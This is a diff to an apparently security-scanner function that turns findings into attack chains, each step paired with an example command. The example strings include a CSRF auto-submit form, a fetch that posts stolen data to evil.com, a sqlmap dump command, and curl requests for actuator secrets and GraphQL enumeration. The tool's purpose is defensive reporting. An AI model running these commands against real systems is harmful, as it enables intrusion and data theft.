@@ -20,22 +20,35 @@ def correlate(report: Any) -> List[AttackChain]:
     chains: List[AttackChain] = []
     if isinstance(report, list):
         findings = report
-        target_url = "https://target"
+        target_url = ""
+        for f in findings:
+            u = getattr(f, "url", "") or ""
+            if u.startswith(("http://", "https://")):
+                p = urlparse(u)
+                if p.scheme and p.netloc:
+                    target_url = f"{p.scheme}://{p.netloc}"
+                    break
+        if not target_url:
+            target_url = "https://target"
     else:
-        findings = getattr(report, "all_findings", [])
+        findings = getattr(report, "all_findings", []) or []
         target_url = getattr(report, "url", "") or "https://target"
     target_url = target_url.rstrip("/")
 
-    # Build lookup sets for fast checking
+    if not findings:
+        return []
+
+    # Build normalized lowercase lookup sets for fast checking
     cats: dict[str, List[Finding]] = {}
     for f in findings:
-        cats.setdefault(f.category, []).append(f)
-
-    titles_lower = {f.title.lower() for f in findings}
-    categories = set(cats.keys())
+        cats.setdefault(str(getattr(f, "category", "") or "").lower(), []).append(f)
 
     # --- Chain 1: Source Code Leak → Credential Theft → Database Access ---
-    git_exposed = _find(cats, "paths", lambda f: ".git" in f.title.lower() or ".git" in f.evidence.lower())
+    git_exposed = _find(
+        cats,
+        "paths",
+        lambda f: (".git" in f.title.lower() or ".git" in f.evidence.lower()) and not _is_blocked_path(f),
+    )
     creds_found = _find(cats, "secrets", lambda f: any(
         s in f.title.lower() for s in ("database", "db_", "mysql", "postgres", "mongo", "redis", "password", "credential")
     ))
@@ -123,7 +136,7 @@ def correlate(report: Any) -> List[AttackChain]:
                 AttackChainStep(
                     description=f"Form lacks CSRF protection: {csrf_missing.title}",
                     finding=csrf_missing, source="forms",
-                    command="// Attacker's page:\n<form action='TARGET/change-password' method='POST' id='f'>\n  <input name='password' value='hacked'>\n</form>\n<script>document.getElementById('f').submit()</script>",
+                    command=f"// Attacker's page:\n<form action='{target_url}/change-password' method='POST' id='f'>\n  <input name='password' value='hacked'>\n</form>\n<script>document.getElementById('f').submit()</script>",
                 ),
             ],
             impact="Attacker tricks logged-in user into visiting a page that auto-submits a form — changing their password, email, or performing other actions.",
@@ -154,34 +167,14 @@ def correlate(report: Any) -> List[AttackChain]:
             remediation="1. Remove DNS records for unused subdomains\n2. Scope cookies to specific subdomains\n3. Use __Host- cookie prefix",
         ))
 
-    # --- Chain 5: CORS Misconfiguration → Data Theft ---
-    cors_vuln = _find(cats, "cors", lambda f: "reflects" in f.title.lower() or "null" in f.title.lower())
+    # --- Chain 5: CORS Misconfiguration → Data Theft (fallback when no sensitive route matched Chain 13) ---
+    cors_vuln_c5 = _find(cats, "cors", lambda f: "reflect" in f.title.lower() or "null" in f.title.lower())
     sensitive_api = _find(cats, "endpoints", lambda f: "api" in f.evidence.lower() or "/api/" in f.evidence.lower())
-
-    if cors_vuln:
-        steps = [AttackChainStep(
-            description=f"CORS vulnerability: {cors_vuln.title}",
-            finding=cors_vuln, source="cors",
-            command="// Attacker's evil.com:\nfetch('TARGET/api/user/data', {credentials:'include'})\n  .then(r => r.json())\n  .then(d => fetch('https://evil.com/steal', {method:'POST', body:JSON.stringify(d)}))",
-        )]
-        if sensitive_api:
-            steps.append(AttackChainStep(
-                description=f"API endpoints discovered: {sensitive_api.evidence[:100]}",
-                finding=sensitive_api, source="endpoints",
-            ))
-        chains.append(AttackChain(
-            name="CORS Bypass → Authenticated Data Theft",
-            severity=Severity.CRITICAL,
-            steps=steps,
-            impact="Attacker's website reads authenticated API responses — stealing user data, tokens, and private information.",
-            time_to_exploit="~5 minutes",
-            remediation="1. Fix CORS to only allow specific trusted origins\n2. Never reflect the Origin header\n3. Don't allow null origin",
-        ))
 
     # --- Chain 6: Exposed Admin + Weak Auth → Full Control ---
     admin_panel = _find_any(cats, ("paths", "endpoints"), lambda f: any(
         "admin" in s.lower() for s in (f.title, f.url, f.evidence)
-    ) and f.severity in (Severity.HIGH, Severity.MEDIUM, Severity.INFO))
+    ))
     no_rate_limit = _find(cats, "headers", lambda f: "rate" in f.title.lower())
     weak_creds = _find(cats, "secrets", lambda f: "default" in f.title.lower() or "admin" in f.evidence.lower())
 
@@ -211,7 +204,7 @@ def correlate(report: Any) -> List[AttackChain]:
         ))
 
     # --- Chain 7: Dangerous Open Ports → Direct Server Compromise ---
-    dangerous_ports = [f for f in findings if f.category in ("portscan", "nmap") and f.severity in (Severity.CRITICAL, Severity.HIGH)]
+    dangerous_ports = [f for f in findings if str(f.category or "").lower() in ("portscan", "nmap") and f.severity in (Severity.CRITICAL, Severity.HIGH)]
     if len(dangerous_ports) >= 2:
         steps = [AttackChainStep(
             description=f"Dangerous service: {dp.title}",
@@ -250,28 +243,35 @@ def correlate(report: Any) -> List[AttackChain]:
             remediation="1. Fix TLS configuration (TLS 1.2+ only)\n2. Enforce HTTPS for all forms\n3. Deploy HSTS with preloading",
         ))
 
-    # --- Chain 7: Verified XSS + Insecure Cookies → Session Hijacking ---
+    # --- Chain 9: Active XSS + Insecure Cookies → Session Hijacking ---
     xss_found = _find(cats, "vulns", lambda f: "xss" in f.title.lower())
-    insecure_cookie = _find(cats, "cookies", lambda f: "httponly" in f.title.lower() or "secure" in f.title.lower())
+    insecure_cookie = _find(cats, "cookies", lambda f: "httponly" in f.title.lower())
+    if not insecure_cookie:
+        insecure_cookie = _find(cats, "headers", lambda f: "httponly" in f.title.lower())
     if xss_found:
+        xss_conf = str(getattr(xss_found, "confidence", "POSSIBLE") or "POSSIBLE").upper()
+        xss_desc_prefix = "Verified XSS vulnerability" if xss_conf == "VERIFIED" else f"{xss_conf.title()} XSS vulnerability"
         steps = [
             AttackChainStep(
-                description=f"Verified XSS vulnerability: {xss_found.title}",
+                description=f"{xss_desc_prefix}: {xss_found.title}",
                 finding=xss_found, source="vulns",
-                command=f"Inject payload into vulnerable parameter",
+                confidence=xss_conf,
+                command="Inject payload into vulnerable parameter",
             ),
         ]
         if insecure_cookie:
             steps.append(AttackChainStep(
                 description=f"Session cookies lack protection: {insecure_cookie.title}",
                 finding=insecure_cookie, source="cookies",
+                confidence=str(getattr(insecure_cookie, "confidence", "POSSIBLE") or "POSSIBLE"),
                 command="Steal session via document.cookie",
             ))
         chains.append(AttackChain(
             name="XSS → Session Hijacking",
             severity=Severity.CRITICAL,
+            confidence=xss_conf,
             steps=steps,
-            impact="Verified XSS allows JavaScript execution in victim's browser. "
+            impact=f"{xss_desc_prefix} allows JavaScript execution in victim's browser. "
                    "Combined with insecure cookies, attacker steals session tokens.",
             time_to_exploit="~5 minutes",
             remediation="1. Fix XSS vulnerability with input sanitization\n"
@@ -279,26 +279,32 @@ def correlate(report: Any) -> List[AttackChain]:
                         "3. Implement Content-Security-Policy",
         ))
 
-    # --- Chain 8: SQL Injection → Full Database Compromise ---
+    # --- Chain 10: SQL Injection → Full Database Compromise ---
     sqli_found = _find(cats, "vulns", lambda f: "sqli" in f.title.lower() or "sql" in f.title.lower())
     if sqli_found:
+        sqli_conf = str(getattr(sqli_found, "confidence", "POSSIBLE") or "POSSIBLE").upper()
+        sqli_desc_prefix = "SQL injection confirmed" if sqli_conf == "VERIFIED" else f"Potential SQL injection ({sqli_conf.lower()})"
+        sqli_target = sqli_found.url or target_url
         sqli_steps = [
             AttackChainStep(
-                description=f"SQL injection confirmed: {sqli_found.title}",
+                description=f"{sqli_desc_prefix}: {sqli_found.title}",
                 finding=sqli_found, source="vulns",
-                command="sqlmap -u 'target_url' --dbs --dump --batch",
+                confidence=sqli_conf,
+                command=f"sqlmap -u '{sqli_target}' --dbs --dump --batch",
             ),
         ]
         if db_port_open:
             sqli_steps.append(AttackChainStep(
                 description=f"Database port is also exposed: {db_port_open.title}",
                 finding=db_port_open, source=db_port_open.category,
+                confidence=str(getattr(db_port_open, "confidence", "POSSIBLE") or "POSSIBLE"),
                 command="Direct database connection with extracted administrative credentials",
             ))
 
         chains.append(AttackChain(
             name="SQL Injection → Database Extraction" + (" & Direct Access" if db_port_open else ""),
             severity=Severity.CRITICAL,
+            confidence=sqli_conf,
             steps=sqli_steps,
             impact="SQL injection provides database access, allowing data extraction, authentication bypass, and potential remote code execution via database features."
                    + (" Exposed database port additionally permits direct external access." if db_port_open else ""),
@@ -308,7 +314,7 @@ def correlate(report: Any) -> List[AttackChain]:
                         "3. Ensure database ports are never accessible from the public internet",
         ))
 
-    # --- Chain 9: Known CVE + Exposed Service → Known Exploit ---
+    # --- Chain 11: Known CVE + Exposed Service → Known Exploit ---
     critical_cve = _find(cats, "cves", lambda f: f.severity == Severity.CRITICAL)
     if critical_cve:
         chains.append(AttackChain(
@@ -327,8 +333,12 @@ def correlate(report: Any) -> List[AttackChain]:
             remediation=f"Upgrade the affected component immediately. {critical_cve.remediation}",
         ))
 
-    # --- Chain 10: Next.js Server Actions Host Reflection + Source Maps → Internal API Compromise ---
-    next_sourcemap = _find_any(cats, ("scenarios", "paths"), lambda f: "source map" in f.title.lower() or ".js.map" in f.title.lower() or "next.js" in f.title.lower())
+    # --- Chain 12: Next.js Server Actions Host Reflection + Source Maps → Internal API Compromise ---
+    next_sourcemap = _find_any(
+        cats,
+        ("scenarios", "paths", "vulns", "javascript"),
+        lambda f: "source map" in f.title.lower() or ".js.map" in f.title.lower() or "next.js" in f.title.lower(),
+    )
     api_endpoints = _find(cats, "endpoints", lambda f: bool(f.title))
     if next_sourcemap and api_endpoints:
         api_url = api_endpoints.url or "/api"
@@ -354,7 +364,7 @@ def correlate(report: Any) -> List[AttackChain]:
             remediation="Disable productionBrowserSourceMaps in next.config.js and validate origin headers on Server Actions.",
         ))
 
-    # --- Chain 11: Spring Boot Actuator + Cloud Metadata / SSRF → Cloud IAM Takeover ---
+    # --- Chain 13: Spring Boot Actuator + Cloud Metadata / SSRF → Cloud IAM Takeover ---
     spring_actuator = _find_any(cats, ("scenarios", "paths"), lambda f: "actuator" in f.title.lower() or "heapdump" in f.title.lower())
     ssrf_vuln = _find_any(cats, ("vulns", "scenarios"), lambda f: "ssrf" in f.title.lower() or "metadata" in f.title.lower())
     if spring_actuator:
@@ -362,7 +372,7 @@ def correlate(report: Any) -> List[AttackChain]:
             AttackChainStep(
                 description=f"Exposed Spring Actuator endpoint leaks environment variables and secrets: {spring_actuator.title}",
                 finding=spring_actuator, source=spring_actuator.category,
-                command="curl -s https://target/actuator/env | jq",
+                command=f"curl -s {target_url}/actuator/env | jq",
             ),
         ]
         if ssrf_vuln:
@@ -380,7 +390,7 @@ def correlate(report: Any) -> List[AttackChain]:
             remediation="Secure or disable sensitive Spring Boot Actuator endpoints (management.endpoints.web.exposure.exclude=env,heapdump).",
         ))
 
-    # --- Chain 12: Subdomain Takeover + OAuth Callback Whitelist → Global Account Hijacking ---
+    # --- Chain 14: Subdomain Takeover + OAuth Callback Whitelist → Global Account Hijacking ---
     takeover_candidate = _find(cats, "subdomains", lambda f: "takeover" in f.title.lower() or "cname" in f.title.lower())
     oauth_finding = _find_any(cats, ("scenarios", "paths", "endpoints"), lambda f: "oauth" in f.title.lower() or "callback" in f.title.lower() or "redirect_uri" in f.title.lower())
     if takeover_candidate and oauth_finding:
@@ -405,57 +415,132 @@ def correlate(report: Any) -> List[AttackChain]:
             remediation="Remove stale DNS CNAME records and strictly whitelist explicit, exact callback URLs in OAuth provider settings.",
         ))
 
-    # --- Chain 13: CORS Origin Reflection + Sensitive API Route → Client-Side Mass Data Exfiltration ---
-    cors_vuln = _find(cats, "cors", lambda f: "cors" in f.title.lower() or "origin" in f.title.lower())
-    sensitive_path = _find_any(cats, ("paths", "endpoints"), lambda f: any(k in f.title.lower() for k in ("user", "profile", "account", "billing", "token", "key", "admin", "api")))
-    if cors_vuln and sensitive_path:
+    # --- Chain 15: CORS Origin Reflection + Sensitive API Route → Client-Side Mass Data Exfiltration ---
+    cors_vuln_c13 = _find(
+        cats,
+        "cors",
+        lambda f: any(k in f.title.lower() for k in ("reflect", "arbitrary", "null", "wildcard", "credentials")),
+    )
+    sensitive_path = _find_any(
+        cats,
+        ("paths", "endpoints"),
+        lambda f: any(k in f.title.lower() for k in ("user", "profile", "account", "billing", "token", "key", "admin", "api")),
+    )
+    if cors_vuln_c13 and sensitive_path:
         chains.append(AttackChain(
             name="CORS Origin Reflection + Sensitive API → Client-Side Data Exfiltration",
             severity=Severity.HIGH,
             steps=[
                 AttackChainStep(
-                    description=f"Server reflects arbitrary or null Origin with credentials: {cors_vuln.title}",
-                    finding=cors_vuln, source="cors",
-                    command=f"curl -H 'Origin: https://attacker.com' -I {cors_vuln.url or 'https://target'}",
+                    description=f"Server reflects arbitrary or null Origin with credentials: {cors_vuln_c13.title}",
+                    finding=cors_vuln_c13, source="cors",
+                    command=f"curl -H 'Origin: https://attacker.com' -I {cors_vuln_c13.url or target_url}",
                 ),
                 AttackChainStep(
                     description=f"Sensitive endpoint exposes private user data: {sensitive_path.title}",
                     finding=sensitive_path, source=sensitive_path.category,
-                    command=f"curl -s -b 'session=victim_cookie' {sensitive_path.url or 'https://target/api/user'}",
+                    command=f"curl -s -b 'session=victim_cookie' {sensitive_path.url or f'{target_url}/api/user'}",
                 ),
             ],
             impact="Malicious website in victim's browser issues authenticated background requests and exfiltrates complete user profile, tokens, and PII.",
             time_to_exploit="~10 minutes to deploy exploitation page",
             remediation="Implement strict whitelist of allowed origins and never mirror arbitrary or null origins in Access-Control-Allow-Origin.",
         ))
-
-    # --- Chain 14: Production GraphQL Introspection + Disclosed IDOR / Batch Mutation ---
-    graphql_vuln = _find_any(cats, ("scenarios", "endpoints", "paths"), lambda f: "graphql" in f.title.lower() and ("introspection" in f.title.lower() or "enabled" in f.title.lower() or "/graphql" in f.title.lower()))
-    if graphql_vuln:
+    elif cors_vuln_c5:
+        steps = [AttackChainStep(
+            description=f"CORS vulnerability: {cors_vuln_c5.title}",
+            finding=cors_vuln_c5, source="cors",
+            command=f"// Attacker's evil.com:\nfetch('{target_url}/api/user/data', {{credentials:'include'}})\n  .then(r => r.json())\n  .then(d => fetch('https://evil.com/steal', {{method:'POST', body:JSON.stringify(d)}}))",
+        )]
+        if sensitive_api:
+            steps.append(AttackChainStep(
+                description=f"API endpoints discovered: {sensitive_api.evidence[:100]}",
+                finding=sensitive_api, source="endpoints",
+            ))
         chains.append(AttackChain(
-            name="GraphQL Introspection → Batched Mutation Rate-Limit Bypass",
-            severity=Severity.HIGH,
-            steps=[
-                AttackChainStep(
-                    description=f"GraphQL introspection exposes complete API schema and unpublished mutations: {graphql_vuln.title}",
-                    finding=graphql_vuln, source=graphql_vuln.category,
-                    command="graphql-voyager or clairvoyance https://target/graphql",
-                ),
-                AttackChainStep(
-                    description="Array query batching bypasses application rate-limiting for mass brute force or enumeration",
-                    finding=graphql_vuln, source=graphql_vuln.category,
-                    command='curl -X POST https://target/graphql -H "Content-Type: application/json" -d \'[{"query":"query{user(id:1){email}}"},{"query":"query{user(id:2){email}}"}]\'',
-                ),
-            ],
-            impact="Complete backend data model and hidden administrative mutations exposed; rate-limits bypassed via batched queries.",
-            time_to_exploit="~10 minutes",
-            remediation="Disable introspection in production and enforce query complexity and batch size limits.",
+            name="CORS Bypass → Authenticated Data Theft",
+            severity=Severity.CRITICAL,
+            steps=steps,
+            impact="Attacker's website reads authenticated API responses — stealing user data, tokens, and private information.",
+            time_to_exploit="~5 minutes",
+            remediation="1. Fix CORS to only allow specific trusted origins\n2. Never reflect the Origin header\n3. Don't allow null origin",
         ))
 
-    # --- Chain 15: HTTP Request Smuggling + Unkeyed Header → Web Cache Poisoning ---
+    # --- Chain 16: Production GraphQL Introspection + Disclosed IDOR / Batch Mutation ---
+    graphql_vuln = _find_any(
+        cats,
+        ("graphql", "scenarios", "endpoints", "paths"),
+        lambda f: (
+            "introspection" in f.title.lower()
+            and "discovered" not in f.title.lower()
+            and f.severity != Severity.INFO
+        ),
+    )
+    if graphql_vuln:
+        graphql_url = graphql_vuln.url or f"{target_url}/graphql"
+        graphql_secondary = _find_any(
+            cats,
+            ("graphql", "bola", "vulns", "endpoints"),
+            lambda f: (
+                f is not graphql_vuln
+                and any(k in f.title.lower() for k in ("batch", "idor", "bola"))
+                and not any(neg in f.title.lower() for neg in ("disabled", "blocked", "not supported", "rejected", "400"))
+                and (getattr(f, "metadata", None) or {}).get("batching_allowed") is not False
+            ),
+        )
+        if graphql_secondary:
+            chains.append(AttackChain(
+                name="GraphQL Introspection → Batched Mutation Rate-Limit Bypass",
+                severity=Severity.HIGH,
+                steps=[
+                    AttackChainStep(
+                        description=f"GraphQL introspection exposes complete API schema and unpublished mutations: {graphql_vuln.title}",
+                        finding=graphql_vuln, source=graphql_vuln.category,
+                        command=f"graphql-voyager or clairvoyance {graphql_url}",
+                    ),
+                    AttackChainStep(
+                        description=f"Array query batching or object authorization flaw enables rate-limit bypass / enumeration: {graphql_secondary.title}",
+                        finding=graphql_secondary, source=graphql_secondary.category,
+                        command=f"curl -X POST {graphql_url} -H \"Content-Type: application/json\" -d '[{{\"query\":\"query{{user(id:1){{email}}}}\"}},{{\"query\":\"query{{user(id:2){{email}}}}\"}}]'".replace("'", "'"),
+                    ),
+                ],
+                impact="Complete backend data model and hidden administrative mutations exposed; rate-limits bypassed via batched queries or object-level authorization flaws.",
+                time_to_exploit="~10 minutes",
+                remediation="Disable introspection in production and enforce query complexity, batch size limits, and object-level authorization.",
+            ))
+        else:
+            chains.append(AttackChain(
+                name="GraphQL Introspection → Schema & Mutation Exposure",
+                severity=Severity.MEDIUM,
+                confidence=str(getattr(graphql_vuln, "confidence", "POSSIBLE") or "POSSIBLE"),
+                steps=[
+                    AttackChainStep(
+                        description=f"GraphQL introspection exposes complete API schema and unpublished mutations: {graphql_vuln.title}",
+                        finding=graphql_vuln, source=graphql_vuln.category,
+                        command=f"graphql-voyager or clairvoyance {graphql_url}",
+                    ),
+                    AttackChainStep(
+                        description="Enumerate hidden queries, mutations, and authorization boundaries from extracted schema",
+                        finding=None, source=graphql_vuln.category,
+                        confidence="POSSIBLE",
+                        command=f"curl -X POST {graphql_url} -H \"Content-Type: application/json\" -d '{{\"query\":\"query{{__schema{{types{{name}}}}}}\"}}'",
+                    ),
+                ],
+                impact="Complete backend data model and hidden administrative mutations exposed via introspection.",
+                time_to_exploit="~10 minutes",
+                remediation="Disable schema introspection in production environments.",
+            ))
+
+    # --- Chain 17: HTTP Request Smuggling + Unkeyed Header → Web Cache Poisoning ---
     smuggling_vuln = _find_any(cats, ("scenarios", "vulns"), lambda f: "smuggling" in f.title.lower() or "cl.te" in f.title.lower() or "desync" in f.title.lower())
     if smuggling_vuln:
-        smuggle_cmd = smuggling_vuln.metadata.get('poc_curl') or 'curl -X POST https://target -H "Transfer-Encoding: chunked"'
+        smuggle_target = smuggling_vuln.url or target_url
+        smuggle_cmd = smuggling_vuln.metadata.get('poc_curl') or f'curl -X POST {smuggle_target} -H "Transfer-Encoding: chunked"'
+        cache_secondary = _find_any(
+            cats,
+            ("headers", "scenarios", "vulns"),
+            lambda f: f is not smuggling_vuln and ("cache" in f.title.lower() or "proxy" in f.title.lower()),
+        )
         chains.append(AttackChain(
             name="HTTP Request Smuggling → Persistent Web Cache Poisoning",
             severity=Severity.CRITICAL,
@@ -467,8 +552,8 @@ def correlate(report: Any) -> List[AttackChain]:
                 ),
                 AttackChainStep(
                     description="Prefix request injects malicious response into shared reverse proxy cache",
-                    finding=smuggling_vuln, source=smuggling_vuln.category,
-                    command="smuggler.py -u https://target -v",
+                    finding=cache_secondary, source=cache_secondary.category if cache_secondary else smuggling_vuln.category,
+                    command=f"smuggler.py -u {smuggle_target} -v",
                 ),
             ],
             impact="Attacker poisons CDN cache to serve malicious JavaScript to all visitors or hijack incoming authenticated requests.",
@@ -486,9 +571,21 @@ def correlate(report: Any) -> List[AttackChain]:
     return unique_chains
 
 
+def _is_blocked_path(f: Finding) -> bool:
+    """Return True if a path finding represents an HTTP 401/403/404 blocked or inaccessible path."""
+    meta = getattr(f, "metadata", None) or {}
+    sc = meta.get("status_code")
+    if sc in (401, 403, 404) or str(sc) in ("401", "403", "404"):
+        return True
+    ev_lower = str(getattr(f, "evidence", "") or "").lower()
+    if "http 403" in ev_lower or "403 forbidden" in ev_lower or "access is denied" in ev_lower:
+        return True
+    return False
+
+
 def _find(cats: dict, category: str, predicate) -> Finding | None:
     """Find the first finding in a category matching a predicate."""
-    for f in cats.get(category, []):
+    for f in cats.get(str(category or "").lower(), []):
         if predicate(f):
             return f
     return None
